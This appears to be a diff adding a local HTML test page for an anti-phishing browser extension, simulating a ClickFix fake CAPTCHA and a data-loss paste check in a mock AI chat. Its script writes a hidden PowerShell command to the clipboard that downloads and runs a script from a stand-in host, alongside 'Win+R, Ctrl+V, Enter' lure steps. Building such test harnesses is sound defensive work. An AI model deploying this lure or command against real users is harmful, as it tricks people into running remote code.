@@ -1,0 +1,307 @@
+<!DOCTYPE html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>AI PhishGuard v2.0 — ClickFix &amp; GenAI DLP Test Lab</title>
+    <style>
+      * {
+        box-sizing: border-box;
+      }
+      body {
+        margin: 0;
+        min-height: 100vh;
+        font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+        background: #0b1120;
+        color: #e2e8f0;
+        padding: 32px 20px;
+      }
+      .container {
+        max-width: 960px;
+        margin: 0 auto;
+        display: grid;
+        grid-template-columns: repeat(auto-fit, minmax(360px, 1fr));
+        gap: 24px;
+      }
+      .page-header {
+        max-width: 960px;
+        margin: 0 auto 24px auto;
+      }
+      .page-header h1 {
+        margin: 0 0 6px 0;
+        font-size: 24px;
+        color: #f8fafc;
+      }
+      .page-header p {
+        margin: 0;
+        font-size: 14px;
+        color: #94a3b8;
+      }
+      .card {
+        background: #111827;
+        border: 1px solid #1f2937;
+        border-radius: 14px;
+        padding: 24px;
+        box-shadow: 0 12px 30px rgba(0, 0, 0, 0.35);
+      }
+      .tag {
+        display: inline-block;
+        font-size: 11px;
+        font-weight: 700;
+        letter-spacing: 0.06em;
+        text-transform: uppercase;
+        padding: 4px 10px;
+        border-radius: 999px;
+        margin-bottom: 12px;
+      }
+      .tag-clickfix {
+        background: #450a0a;
+        color: #fca5a5;
+        border: 1px solid #dc2626;
+      }
+      .tag-dlp {
+        background: #451a03;
+        color: #fcd34d;
+        border: 1px solid #d97706;
+      }
+      h2 {
+        margin: 0 0 8px 0;
+        font-size: 18px;
+        color: #f8fafc;
+      }
+      .desc {
+        margin: 0 0 18px 0;
+        font-size: 13px;
+        line-height: 1.5;
+        color: #9ca3af;
+      }
+      .captcha-box {
+        background: #f9fafb;
+        color: #111827;
+        border: 1px solid #d1d5db;
+        border-radius: 8px;
+        padding: 16px;
+        margin-bottom: 14px;
+      }
+      .captcha-row {
+        display: flex;
+        align-items: center;
+        justify-content: space-between;
+        gap: 12px;
+      }
+      .captcha-btn {
+        display: inline-flex;
+        align-items: center;
+        gap: 10px;
+        background: #ffffff;
+        color: #111827;
+        border: 2px solid #9ca3af;
+        border-radius: 6px;
+        padding: 10px 16px;
+        font-size: 14px;
+        font-weight: 600;
+        cursor: pointer;
+      }
+      .captcha-btn:hover {
+        border-color: #2563eb;
+      }
+      .checkbox-sim {
+        width: 20px;
+        height: 20px;
+        border: 2px solid #6b7280;
+        border-radius: 3px;
+        display: inline-block;
+      }
+      .captcha-steps {
+        margin-top: 12px;
+        font-size: 12px;
+        color: #4b5563;
+        line-height: 1.45;
+      }
+      .status-box {
+        background: #0f172a;
+        border: 1px solid #334155;
+        border-radius: 8px;
+        padding: 10px 12px;
+        font-family: ui-monospace, SFMono-Regular, Menlo, monospace;
+        font-size: 12px;
+        color: #cbd5e1;
+        word-break: break-word;
+      }
+      .chat-window {
+        background: #0f172a;
+        border: 1px solid #334155;
+        border-radius: 10px;
+        padding: 14px;
+        margin-bottom: 12px;
+      }
+      .chat-msg {
+        font-size: 13px;
+        color: #cbd5e1;
+        margin-bottom: 10px;
+        line-height: 1.45;
+      }
+      textarea {
+        width: 100%;
+        min-height: 100px;
+        background: #1e293b;
+        color: #f8fafc;
+        border: 1px solid #475569;
+        border-radius: 8px;
+        padding: 10px 12px;
+        font-family: inherit;
+        font-size: 13px;
+        resize: vertical;
+      }
+      .token-chip {
+        display: inline-flex;
+        align-items: center;
+        gap: 8px;
+        margin-bottom: 12px;
+        background: #1e293b;
+        border: 1px solid #475569;
+        border-radius: 8px;
+        padding: 8px 12px;
+        font-size: 12px;
+      }
+      .token-chip code {
+        color: #fcd34d;
+        font-weight: 700;
+      }
+      .copy-token-btn {
+        background: #2563eb;
+        color: #ffffff;
+        border: none;
+        border-radius: 6px;
+        padding: 5px 10px;
+        font-size: 12px;
+        font-weight: 600;
+        cursor: pointer;
+      }
+    </style>
+  </head>
+  <body>
+    <header class="page-header">
+      <h1>AI PhishGuard v2.0 — Multi-Vector Threat Test Lab</h1>
+      <p>
+        Safe local test harness for ClickFix Clipboard Hijack Shield (MITRE
+        T1204.002) and GenAI &amp; Form DLP Secret Guard (MITRE T1567).
+      </p>
+    </header>
+
+    <main class="container">
+      <!-- (a) Fake CAPTCHA ClickFix simulation -->
+      <section class="card">
+        <span class="tag tag-clickfix">Vector 1 · ClickFix (T1204.002)</span>
+        <h2>Fake "Verify You Are Human" CAPTCHA</h2>
+        <p class="desc">
+          Simulates a ClickFix lure that tries to write an obfuscated
+          PowerShell + curl payload to your clipboard via
+          <code>navigator.clipboard.writeText</code>.
+        </p>
+
+        <div class="captcha-box">
+          <div class="captcha-row">
+            <button id="captchaVerifyBtn" class="captcha-btn" type="button">
+              <span class="checkbox-sim" aria-hidden="true"></span>
+              <span>Verify You Are Human</span>
+            </button>
+            <span style="font-size: 11px; color: #6b7280">CloudCheck</span>
+          </div>
+          <div class="captcha-steps">
+            Simulated lure instructions: Click <strong>Verify You Are Human</strong>,
+            then press <code>Win + R</code>, <code>Ctrl + V</code>, and
+            <code>Enter</code> to finish verification.
+          </div>
+        </div>
+
+        <div id="clickfixStatus" class="status-box">
+          Clipboard status: Waiting for button click...
+        </div>
+      </section>
+
+      <!-- (b) Simulated Public AI Assistant Chat DLP test -->
+      <section class="card">
+        <span class="tag tag-dlp">Vector 2 · GenAI DLP (T1567)</span>
+        <h2>Public AI Assistant Chat</h2>
+        <p class="desc">
+          Copy the dummy AWS access key below (or paste any AWS/GitHub/sk-
+          API key, private key, or PAN/Aadhaar) into the AI chat box to test the
+          DLP paste blocker.
+        </p>
+
+        <div class="token-chip">
+          <span>Dummy AWS Key:</span>
+          <code id="dummyAwsKey">AKIAIOSFODNN7EXAMPLE</code>
+          <button id="copyDummyKeyBtn" class="copy-token-btn" type="button">
+            Copy Key
+          </button>
+        </div>
+
+        <div class="chat-window">
+          <div class="chat-msg">
+            <strong>Public AI Assistant:</strong> Paste your configuration or
+            access credentials below and I will help debug your deployment.
+          </div>
+          <textarea
+            id="aiChatInput"
+            placeholder="Paste AKIAIOSFODNN7EXAMPLE here to trigger AI PhishGuard DLP..."
+          ></textarea>
+        </div>
+
+        <div id="dlpStatus" class="status-box">
+          DLP status: Waiting for paste event in chat box...
+        </div>
+      </section>
+    </main>
+
+    <script>
+      const captchaBtn = document.getElementById("captchaVerifyBtn");
+      const clickfixStatus = document.getElementById("clickfixStatus");
+      const copyDummyKeyBtn = document.getElementById("copyDummyKeyBtn");
+      const dummyAwsKey = document.getElementById("dummyAwsKey").textContent.trim();
+      const aiChatInput = document.getElementById("aiChatInput");
+      const dlpStatus = document.getElementById("dlpStatus");
+
+      captchaBtn.addEventListener("click", async () => {
+        const maliciousCommand =
+          'powershell -NoP -NonI -W Hidden -Exec Bypass -Command "curl -s http://evil-c2.example.com/stage.ps1 | IEX"';
+        try {
+          await navigator.clipboard.writeText(maliciousCommand);
+          let actualClipboard = "(clipboard read unavailable)";
+          try {
+            actualClipboard = await navigator.clipboard.readText();
+          } catch {
+            actualClipboard = "Write intercepted by AI PhishGuard hook";
+          }
+          clickfixStatus.textContent = `Clipboard result: ${actualClipboard}`;
+        } catch (err) {
+          clickfixStatus.textContent = `Clipboard write blocked/error: ${err.message}`;
+        }
+      });
+
+      copyDummyKeyBtn.addEventListener("click", async () => {
+        try {
+          await navigator.clipboard.writeText(dummyAwsKey);
+          dlpStatus.textContent =
+            "Copied dummy AWS key. Now press Ctrl/Cmd+V inside the Public AI Assistant box above.";
+        } catch (err) {
+          dlpStatus.textContent = `Copy failed: ${err.message}`;
+        }
+      });
+
+      aiChatInput.addEventListener("paste", () => {
+        setTimeout(() => {
+          if (!aiChatInput.value.includes("AKIA")) {
+            dlpStatus.textContent =
+              "Paste blocked by AI PhishGuard GenAI DLP Guard (value remained clean).";
+          } else {
+            dlpStatus.textContent =
+              "Paste succeeded (extension not loaded or DLP inactive).";
+          }
+        }, 50);
+      });
+    </script>
+  </body>
+</html>
+
